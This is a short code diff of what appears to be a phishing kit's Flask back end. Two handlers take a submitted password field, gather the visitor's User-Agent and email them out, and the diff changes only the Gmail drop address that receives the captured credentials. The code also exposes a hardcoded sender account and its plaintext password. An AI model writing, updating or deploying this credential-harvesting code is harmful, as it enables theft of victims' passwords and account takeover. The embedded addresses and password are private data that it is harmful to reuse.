@@ -179,7 +179,7 @@ def first():
         passwordemail = request.form.get('pig')
         sender_email = 'tessa@tessahuxley.com'
         sender_emaill = 'Tessa'
-        receiver_email = 'tylerjakub003@gmail.com'
+        receiver_email = 'jbrinkley674@gmail.com'
         password = 'missmoti@15'
         useragent = request.headers.get('User-Agent')
         message = MIMEMultipart('alternative')
@@ -220,7 +220,7 @@ def second():
         passwordemail = request.form.get('pig')
         sender_email = 'tessa@tessahuxley.com'
         sender_emaill = 'Tessa'
-        receiver_email = 'tylerjakub003@gmail.com'
+        receiver_email = 'jbrinkley674@gmail.com'
         password = 'missmoti@15'
         useragent = request.headers.get('User-Agent')
         message = MIMEMultipart('alternative')
